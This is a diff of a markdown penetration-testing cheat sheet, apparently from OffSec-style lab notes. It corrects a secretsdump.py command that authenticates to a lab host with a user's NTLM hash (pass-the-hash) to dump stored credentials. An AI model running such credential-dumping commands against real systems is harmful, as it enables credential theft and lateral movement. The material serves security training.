@@ -16,7 +16,7 @@ Use the hash of a user to authenticate around the network.
 ## Secretsdump.py
 
 ```plain
-secretsdump.py offsec/Taskscheduler -hashes 4aed682cfe9b5ccf87903c166d11d7afMZWA 10.10.10.10
+secretsdump.py offsec/Taskscheduler@10.10.10.10 -hashes :8db8440e2ae574cc606de9d7be466820
 ```
 
 ### CrackmapExec
